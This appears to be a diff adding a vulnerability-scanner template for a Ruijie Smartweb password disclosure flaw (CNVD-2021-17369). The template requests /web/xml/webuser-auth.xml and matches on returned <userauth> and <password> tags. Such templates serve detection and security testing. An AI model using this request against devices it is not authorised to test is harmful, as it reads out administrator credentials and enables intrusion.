@@ -1,0 +1,25 @@
+id: CNVD-2021-17369
+info:
+  name: Ruijie Smartweb Management System Password Information Disclosure
+  severity: high
+  tags:
+  - cnvd2021
+  - cnvd
+  - ruijie
+  - disclosure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/web/xml/webuser-auth.xml'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <userauth>
+    - <password>
+  - type: status
+    status:
+    - 200
